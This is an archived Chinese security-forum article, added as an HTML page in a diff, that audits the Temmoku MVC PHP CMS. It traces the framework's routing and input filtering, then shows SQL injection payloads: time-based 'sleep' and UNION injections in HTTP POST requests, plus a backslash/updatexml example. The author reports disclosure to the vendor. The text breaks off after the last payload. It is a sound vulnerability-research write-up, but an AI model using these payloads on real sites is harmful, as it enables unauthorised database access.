@@ -1,0 +1,406 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>通读审计之天目MVC</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>通读审计之天目MVC</h1>
+
+<div class="meta">
+
+作者：heihu577
+
+<br>
+
+发布时间：2020-07-17 10:47:29
+
+<br>
+
+浏览：11318
+
+&nbsp;&nbsp;
+
+评论：20
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">通读审计之天目MVC</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2020-07-17 10:47:29</span>
+<span class="meta_comments"><a href="articles-57148.html#comments">20</a></span>
+                        <span class="meta_author"><a href="members-profile-12029.html" title="heihu577" rel="author" class="article-meta-data"><i class="fa fa-user"></i>heihu577</a></span>
+                        <span class="meta_eyes">11318</span>
+                        <span class="meta_thumbs_up">9</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+<strong><font size="4">0x00 前言</font></strong><br>
+天目MVC是天目网络科技有限公司开发的一款专业的PHP+MYSQL产品，采用自主MVC构架。<br>
+我们今天所通读的CMS为天目MVC，从了解框架运行原理到漏洞挖掘。<br>
+源码下载地址：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.a5xiazai.com%2Fphp%2F141613.html" target="_blank">https://www.a5xiazai.com/php/141613.html</a><br>
+官网下载渠道：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/20071710208c7adcc84607fdee.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/20071710208c7adcc84607fdee.png" class="size-full visible animated" width="480px"></a></div><br>
+因为本篇文章涉及到前台漏洞，笔者已将漏洞信息提交给官网，官网已经更新并将漏洞修补。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/200717102067f7141cdd519369.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/200717102067f7141cdd519369.png" class="size-full visible animated" width="480px"></a></div><br>
+（笔者已发表到FreeBuf：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.freebuf.com%2Fvuls%2F243137.html" target="_blank">https://www.freebuf.com/vuls/243137.html</a>）<br>
+<strong><font size="4">0x01 MVC的了解</font></strong><br>
+我们看一下index.php的整个结构<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/200717102238f3a238a08feb2e.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/200717102238f3a238a08feb2e.png" class="size-full visible animated" width="480px"></a></div><br>
+Woo，定义了这么多的常量，我们先不着急看每个常量是什么，目光到25行的require 'temmoku'.DS.'run.php';<br>
+包含了'temmoku'.DS.'run.php'，其中DS在index.php中的第16行所定义，值为目录中的斜杠(\)。<br>
+那么我们跟进run.php文件看一下到底是怎么玩儿的<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/20071710224cb34b8d8452bd3a.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/20071710224cb34b8d8452bd3a.png" class="size-full visible animated" width="480px"></a></div><br>
+哇，看到这么多define肯定会问笔者，这么多的常量我要一个一个记住吗？这样岂不是很麻烦。<br>
+答案是不需要每个都记录一下的，常量是不会变化的量，整个程序的运行中定义一次就不能修改。我们通过这一点，结合PHP给出的常量查询函数，在程序运行中的末尾全部提取。这里贴出代码：<div id="code0"><pre><code class="php">foreach(get_defined_constants(true)['user'] as $k=&gt;$v){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; echo $k.'---'.$v."\r\n";<br>
+}</code></pre></div>将它放在index.php的末尾。通过源代码查看这些常量，然后复制到我们一个记事本中，审计中需要用到时，我们再进行查询。<br>
+如图：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/2007171022485a17803b39ecae.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/2007171022485a17803b39ecae.png" class="size-full visible animated" width="480px"></a></div><br>
+这样我们就可以不在常量方面浪费很多时间，当然了，常量可能根据外部参数而变化，也就是说，我们这样定义：define(‘XXX’,$_GET[‘XXX’])，也是需要注意一下的，以免后期审计蒙圈。<br>
+好，关于常量我们是不需要再看多少了，下面我们回到run.php文件中，继续通读。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/200717102371fc24ee5d5f87c0.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/200717102371fc24ee5d5f87c0.png" class="size-full visible animated" width="480px"></a></div><br>
+可以看到包含了Temmoku.’functions.php’文件，这个时候我们的小记事本就有它的用途了，我们在记事本中进行搜索。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/2007171023e07b1c626719c11d.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/2007171023e07b1c626719c11d.png" class="size-full visible animated" width="480px"></a></div><br>
+这样的话也就是包含了&nbsp;&nbsp;D:\phpstudy_pro\WWW\temmoku\temmoku\functions.php 文件，我们打开temmoku/functions.php文件进行读取。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/2007171024bbeec33e9b4e4528.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/2007171024bbeec33e9b4e4528.png" class="size-full visible animated" width="480px"></a></div><br>
+可以清晰的看到functions.php文件中定义了超多函数，除此之外我们要注意的是functions.php文件中到底是不是只定义了一些公共方法，有没有写其他的语句。这里笔者大致浏览了一下只是定义了许多的方法，所以我们回到run.php再次进行通读。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/20071710244b04c95432c0c1b5.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/20071710244b04c95432c0c1b5.png" class="size-full visible animated" width="480px"></a></div><br>
+包含temmoku/app.php文件，我们打开看一下。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/2007171024ca0d3f09e9e2c5be.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/2007171024ca0d3f09e9e2c5be.png" class="size-full visible animated" width="480px"></a></div><br>
+在run.php文件的末尾有调用新包含进来的app类的run方法，我们看到spl_autoload_register时一定需要注意，因为该函数是用来自动包含文件用的，用来加载出实例化不到的类。它对我们的代码审计起着重要的作用。<br>
+我们来读一下Load_Class静态方法中到底是怎么玩儿的。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/2007171025200cd43acd0babbc.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/2007171025200cd43acd0babbc.png" class="size-full visible animated" width="480px"></a></div><br>
+第82行中调用了str_caps_look方法，这也就是我们之前包含进来的functions.php文件中所定义的方法，但是str_caps_look方法中第一个参数将”\”替换为了”/”是为什么呢？到这里我们需要引发一些猜想，因为PHP中的命名空间使用”\”进行分命名，所以它这里将”\”替换为了”/”也许是为了后期的路径问题。<br>
+我们搜索一下str_caps_look方法看一下它是如何定义的。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/2007171025c7d93491a2dcb467.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/2007171025c7d93491a2dcb467.png" class="size-full visible animated" width="480px"></a></div><br>
+我们第二个参数传进来的是”1”，该函数的功能对于我们现在的情况来说暂时只是将第一个参数中的大写转换为小写了。我们回到app.php文件中继续进行通读。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/20071710251677fb9f53d49e70.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/20071710251677fb9f53d49e70.png" class="size-full visible animated" width="480px"></a></div><br>
+这里我们简单明了的就知道$_class变量中存放的内容了。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/200717102645982f8a945ccaca.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/200717102645982f8a945ccaca.png" class="size-full visible animated" width="480px"></a></div><br>
+到现在我们可以知道传递进来的类名会这样进行包含：./$class.php以及./app/$class.php<br>
+了解完毕后我们回到run.php文件的第17行继续通读。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/20071710264361a70cedfef7c9.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/20071710264361a70cedfef7c9.png" class="size-full visible animated" width="480px"></a></div><br>
+我们清楚的看到setReporting方法进行了一些报错之后等的处理，这一点对于我们后期的报错注入有很大的联系。<br>
+我们再次看到第19行调用了default_config类，我们简单了解一下。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/2007171026dd44cf9bd8c9c6b7.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/2007171026dd44cf9bd8c9c6b7.png" class="size-full visible animated" width="480px"></a></div><br>
+文件的第104-114行处理了一些高速缓冲，而118-120中两次调用了Load_conf方法，我们从functions.php文件中进行查找。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/2007171026037762c1271333eb.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/2007171026037762c1271333eb.png" class="size-full visible animated" width="480px"></a></div><br>
+我们从图中的代码处理逻辑了解到该函数用于包含整个文件夹的。而下面的is_file分支中直接进行了包含文件，C方法我们待会再去了解。<br>
+而程序中包含整个app/conf文件夹，如图:<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/200717102701d629d9b94861de.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/200717102701d629d9b94861de.png" class="size-full visible animated" width="480px"></a></div><br>
+下面我们在app/conf文件夹中创建1.php文件，内容为&lt;?php phpinfo();?&gt;看是否逻辑正确。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/20071710277a7a90c55d43cf89.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/20071710277a7a90c55d43cf89.png" class="size-full visible animated" width="480px"></a></div><br>
+看来逻辑是没有任何问题，我们继续在app.php文件往下通读。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/2007171027474aee1c2271e913.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/2007171027474aee1c2271e913.png" class="size-full visible animated" width="480px"></a></div><br>
+126行包含了version.php，笔者这里简单查看只是返回了该cms版本信息，而127行调用C方法，我们从functions.php看一下C方法中到底是怎么玩的。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/2007171028e7c81c5e5d0c4986.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/2007171028e7c81c5e5d0c4986.png" class="size-full visible animated" width="480px"></a></div><br>
+通过C函数的阅读，我们了解到该方法保存了一些程序变量，而这些变量和常量一样，多且杂乱，对我们代码审计不太友好，下面分享一下笔者遇到这种情况会怎么做。<br>
+我们在C方法中额外增加一个形式参数，然后在index.php中文件末尾调用。如图:<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/2007171028329b45136f0c3f9a.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/2007171028329b45136f0c3f9a.png" class="size-full visible animated" width="480px"></a></div><br>
+在C方法末尾添加形式参数变量后，再从index.php末尾进行调用。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/2007171028ff34cd63606b726f.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/2007171028ff34cd63606b726f.png" class="size-full visible animated" width="480px"></a></div><br>
+随后我们再次将这个非常大的数组保存到我们的记事本中，以方便后期使用。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/20071710292278cb00c7c2d463.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/20071710292278cb00c7c2d463.png" class="size-full visible animated" width="480px"></a></div><br>
+App.php中第127行与129行调用了onlineip方法，我们从functions.php中看一下。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/2007171029bbe1cba0bb2e2578.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/2007171029bbe1cba0bb2e2578.png" class="size-full visible animated" width="480px"></a></div><br>
+这里HTTP_CLIENT_IP没有经过任何过滤与程序验证，直接返回，这里就可能会造成XFF头漏洞。<br>
+OK，我们了解完毕之后继续往下读取。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/2007171029bfa95f21204b4d2f.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/2007171029bfa95f21204b4d2f.png" class="size-full visible animated" width="480px"></a></div><br>
+这里直接进行实例化ruote对象，随后进入Load_Class定义的加载对象方法，我们之前所了解的Load_Class方法有这样一个规则。包含./$class.php或./app/$class.php，传入到这里应该包含的文件名为：./temmoku/ruote.php或./app/temmoku/ruote.php，我们看一下app目录中确实不存在temmoku文件夹，那么我们看一下./temmoku/ruote.php是否存在。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/2007171030a735f70ac77bb433.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/2007171030a735f70ac77bb433.png" class="size-full visible animated" width="480px"></a></div><br>
+OK，那么我们打开ruote.php文件看一下。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/20071710302a002578e45be3ea.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/20071710302a002578e45be3ea.png" class="size-full visible animated" width="480px"></a></div><br>
+当new一个对象时，会进入到__construct魔术方法，那么它的第17-18行是用来加载配置到$_config静态数组，我们看一下记事本中是否存在，以查看我们的逻辑是否正确。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/20071710309b51b7c0bdb7f6f0.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/20071710309b51b7c0bdb7f6f0.png" class="size-full visible animated" width="480px"></a></div><br>
+OK，逻辑正确我们接着往下读取。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/2007171031dd3eaddab876d78f.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/2007171031dd3eaddab876d78f.png" class="size-full visible animated" width="480px"></a></div><br>
+我们知道$_SERVER[‘PATH_INFO’]一般用于MVC静态化的一种访问方式，这里提供了另一种$_GET[‘temmoku_dirs’]的访问方式，现在到了我们路由点，接着往下读取。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/200717103153458c9cc3fdd078.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/200717103153458c9cc3fdd078.png" class="size-full visible animated" width="480px"></a></div><br>
+第29-42行用来检查PATH_INFO，这里对我们代码审计没有太高的要求，我们读取43-54行，这里将PATH_INFO进行分隔以及过滤空格。使访问的路由更规范化。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/20071710314e9080ec47a2a1b0.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/20071710314e9080ec47a2a1b0.png" class="size-full visible animated" width="480px"></a></div><br>
+可以看到RUOTE默认未开启，所以我们第57行的if分支可以暂时不看，下面的80-87行用来过滤.html等字符串来完成伪静态。<br>
+好，我们接着往下读取。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/2007171032b6d74c0ce511171b.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/2007171032b6d74c0ce511171b.png" class="size-full visible animated" width="480px"></a></div><br>
+这里可以看到$_SERVER[PATH_INFO]的第一个传参就是模块了，第92行将$_SERVER[PATH_INFO]分隔为两个数组，第93行获取到第一个参数，第96-113检测网站是否安装的同时对模块进行验证，判断传入的模块$_config数组中MODULE_RUOTE是否存在，存在则定义MODULE常量为$test_module。<br>
+第127-130行如果不存在MODULE常量默认定义为home，让用户访问到home模块。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/20071710320236c2d5dac8e05f.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/20071710320236c2d5dac8e05f.png" class="size-full visible animated" width="480px"></a></div><br>
+终于到了我们的关键时刻，137-139行定义三个外部传递过来的m,c,a，终于定位到控制module（模块）controller（控制器） action（方法）了，admin模块有特例处理，我们放在这里先不管。152-155以及157-161行都是进行包含模块下的function.php文件以及ruote.php文件，但是我们不能高兴的太早，136行中if判断是否存在C(‘URL_RULES’);我们奇怪的发现并没有！<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/200717103232e5010e42743296.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/200717103232e5010e42743296.png" class="size-full visible animated" width="480px"></a></div><br>
+但是没关系，我们保持良好心态继续往下通读。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/200717103258bee540ceba3357.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/200717103258bee540ceba3357.png" class="size-full visible animated" width="480px"></a></div><br>
+果然，山重水复疑无路，柳暗花明又一村。下面对PATH_INFO进行分隔，分别当作控制器与方法，如果不存在则默认都为Index。<br>
+到这里我们都会认为ruote.php文件通读完毕，但是这里有一个小坑。它是析构方法。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/2007171033d79642d8576c2f85.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/2007171033d79642d8576c2f85.png" class="size-full visible animated" width="480px"></a></div><br>
+不然呢，我们都以为这整个框架没有过滤处理，但其实在__destruct中进行过滤了，过滤函数为filtering，可以看到把$_GET、$_POST、$_COOKIE、$_SESSION、$_SERVER统统进行了过滤。<br>
+我们从functions.php文件中看一下filtering是如何定义的。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/2007171033ba2332df433faab7.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/2007171033ba2332df433faab7.png" class="size-full visible animated" width="480px"></a></div><br>
+将外部传进来的key值为：'id','aid','cid','uid','mid','cmid','iid','nid','cityid','proviceid','countyid','townid','upcid','state','reply_id','lid'全部做intval处理，而key值不属于他们则做htmlspecialchars($content,ENT_QUOTES);处理，从第一眼来看，一拳击败SQL注入以及XSS漏洞，过滤还是比较严格的，但是我们发现一个问题ENT_QUOTES作为htmlspecialchars的第二个参数，将标签以及双引号、单引号进行HTML实体化，但是并不会对反斜杠进行转义。如图：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/200717103347face1b37b70ad4.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/200717103347face1b37b70ad4.png" class="size-full visible animated" width="480px"></a></div><br>
+反斜杠\没有被转义，这样在SQL语句中我们可以通过\来对SQL语句进行打乱。前提是有两个可控点。<br>
+例如：SELECT * FROM XXX WHERE A=’1’ AND B=’2’<br>
+在A中插入反斜杠在B中插入攻击语句，SQL语句变为SELECT * FROM XXX WHERE A=’1\’ AND B=’ or updatexml(1,concat(1,user(),1),1) -- ’<br>
+也可以进行SQL注入，第二种情况则是有一个可控点，但是没有被单引号包裹。<br>
+并且可控点A以及可控点B如果是由外部传递，都不可以键值为：'id','aid','cid','uid','mid','cmid','iid','nid','cityid','proviceid','countyid','townid','upcid','state','reply_id','lid'<br>
+好了，了解完过滤部分后继续往下通读代码。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/20071710343db6e84f11e13329.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/20071710343db6e84f11e13329.png" class="size-full visible animated" width="480px"></a></div><br>
+因为PHP默认关掉此拓展，所以我们一带而过。<br>
+终于将ruote.php读完了，我们回到app.php中继续通读。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/2007171034dbba3d83a47efc92.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/2007171034dbba3d83a47efc92.png" class="size-full visible animated" width="480px"></a></div><br>
+App.php文件第21行用于日志处理，默认为0，我们也暂时不看。继续往下读取。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/2007171034ee49db88f9ef9c58.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/2007171034ee49db88f9ef9c58.png" class="size-full visible animated" width="480px"></a></div><br>
+第69行已经告知我们如何定位到某个模块，某个控制器，某个方法了。<br>
+我们可以清晰的知道网站如何运行。下面是规划的两种模块/控制器/方法访问规则<br>
+一：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.temmoku.com%2F" target="_blank">http://www.temmoku.com/</a>模块名/控制器/方法 所对应的文件路径为 ./app/模块名/controller/控制器.php<br>
+所对应的方法则是传递过来的方法。<br>
+二：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.temmoku.com%2F%3Ftemmoku_dirs%3D" target="_blank">http://www.temmoku.com/?temmoku_dirs=</a>模块名/控制器名/方法名 所对应的文件路径为 ./app/模块名/controller/控制器.php<br>
+所对应的方法则是传递过来的方法。<br>
+<br>
+下面我们在app/user/controller/文件夹下创建我们自己的控制器，来看是否可以正常访问到我们定义的自定义方法。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/2007171035bd1c0cf5b3ea9c9e.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/2007171035bd1c0cf5b3ea9c9e.png" class="size-full visible animated" width="480px"></a></div><br>
+创建heihu.php，文件内容为<div id="code1"><pre><code>&lt;?php<br>
+namespace user\controller;<br>
+class heihu{<br>
+&nbsp; &nbsp; &nbsp; &nbsp; public function index(){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; echo 'Ok~';<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+}</code></pre></div>访问URL:<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.temmoku.com%2F%3Ftemmoku_dirs%3Duser%2Fheihu%2Findex" target="_blank">http://www.temmoku.com/?temmoku_dirs=user/heihu/index</a><br>
+运行结果：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/20071710357111e3dc4f2714c3.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/20071710357111e3dc4f2714c3.png" class="size-full visible animated" width="480px"></a></div><br>
+整个框架思路清晰，我们开始挖掘漏洞。<br>
+<strong><font size="4">0x02 SQL注入的摸索</font></strong><br>
+我们在了解框架时知道，全局进行了htmlspecialchars过滤，并且我们知道有两种存在SQL注入的情况，第一种情况：有两个可控点、第二种情况：有一个可控点，并且没有被引号包裹。这两种情况发送的请求Key都不能为<br>
+'id','aid','cid','uid','mid','cmid','iid','nid','cityid','proviceid','countyid','townid','upcid','state','reply_id','lid'<br>
+我们通过Notepad++的全局搜索功能，搜索“' AND ”来看一下<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/200717103614704a94111df7ef.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/200717103614704a94111df7ef.png" class="size-full visible animated" width="480px"></a></div><br>
+笔者在这里并没有找到可利用的点，接着我们查找“' OR ”<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/2007171036e66904d9354ba16e.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/2007171036e66904d9354ba16e.png" class="size-full visible animated" width="480px"></a></div><br>
+也没有给出我们想要的结果。<br>
+<strong><font size="4">0x03 后台SQL注入漏洞</font></strong><br>
+在0x02中我们的猜想没有成功，这个时候我们可以通过Seay源代码审计系统来进行漏洞查找。但笔者并没有使用工具。<br>
+通过笔者以往的审计经验，存在SQL注入大多情况下会在Mysql中的WHERE语句中的in关键字，我们通过Notepad++来全局查找一下“in (”<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/20071710369fb792452b07516e.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/20071710369fb792452b07516e.png" class="size-full visible animated" width="480px"></a></div><br>
+我们可以看到$_POST[uiddb]中，uiddb并不在过滤范围，所以这里有可能会造成SQL注入漏洞。<br>
+这里使用了db类，笔者简单观看了一下，开发者写出的db类类似于TP框架中的db类。<br>
+这里构造HTTP包<div id="code2"><pre><code>POST /?temmoku_dirs=admin/user/state HTTP/1.1<br>
+Host: [url]www.temmoku.com[/url]<br>
+Content-Type: application/x-www-form-urlencoded<br>
+Content-Length: 37<br>
+cookie:管理员的COOKIE信息<br>
+<br>
+uiddb[]=1&amp;uiddb[]=2) and sleep(5) -- </code></pre></div>运行结果：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/2007171037ba01495579e2f219.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/2007171037ba01495579e2f219.png" class="size-full visible animated" width="480px"></a></div><br>
+后台存在一处SQL盲注漏洞，可是我们并不喜欢后台怎么办？（/坏坏的笑）<br>
+<strong><font size="4">0x04 前台SQL注入漏洞（一）</font></strong><br>
+我们紧接着上一次的“in (”关键字查询结果，来往下翻一翻是否存在前台漏洞。<br>
+我们寻寻觅觅看到user模块中comment控制器的del方法存在in关键字<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/2007171037379146d811eccdf9.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/2007171037379146d811eccdf9.png" class="size-full visible animated" width="480px"></a></div><br>
+我们看到进行检测$_config数组中下标为comment_del的值，这个时候我们需要进入后台设置一下：1. 开启站点注册用户功能 2. 允许站点用户删除自己的评论<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/20071710375cac33fe4867a61d.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/20071710375cac33fe4867a61d.png" class="size-full visible animated" width="480px"></a></div><br>
+首先安装两个插件，然后进入home设置<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/2007171037397b810d74adc175.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/2007171037397b810d74adc175.png" class="size-full visible animated" width="480px"></a></div><br>
+设置允许删除自己的评论<br>
+然后我们构造HTTP请求包<div id="code3"><pre><code>POST /?temmoku_dirs=user/comment/del HTTP/1.1<br>
+Host: [url]www.temmoku.com[/url]<br>
+Content-Type: application/x-www-form-urlencoded<br>
+Cookie:普通用户的COOKIE<br>
+Content-Length: 64<br>
+<br>
+iddb[]=1212&amp;iddb[]=1212) UNION SELECT 1,2,3,4,sleep(5),6,7,8 -- </code></pre></div>请求结果：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/20071710385cae641fdda1a609.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/20071710385cae641fdda1a609.png" class="size-full visible animated" width="480px"></a></div><br>
+<strong><font size="4">0x04 前台SQL注入漏洞（二）</font></strong><br>
+但是后台默认关闭”是否允许删除自己的评论”配置项，我们肯定不高兴的，怎么办呢？继续往下翻！<br>
+我们寻寻觅觅找到了第二个注入点，如图：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/2007171038ebfc1bb944ad3f40.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/2007171038ebfc1bb944ad3f40.png" class="size-full visible animated" width="480px"></a></div><br>
+该注入点无需开启”是否允许删除自己的评论”配置项，我们现在从后台将它关闭。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/200717103880593b157b1c6973.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/200717103880593b157b1c6973.png" class="size-full visible animated" width="480px"></a></div><br>
+构造HTTP请求包：<div id="code4"><pre><code>POST /?temmoku_dirs=user/sms/del HTTP/1.1<br>
+Host: [url]www.temmoku.com[/url]<br>
+Content-Type: application/x-www-form-urlencoded<br>
+Connection: close<br>
+Cookie:普通用户的COOKIE<br>
+Content-Length: 53<br>
+<br>
+iddb[]=11111) UNION SELECT 1,2,sleep(3),4,5,6,7,8 -- </code></pre></div>请求结果：<br>
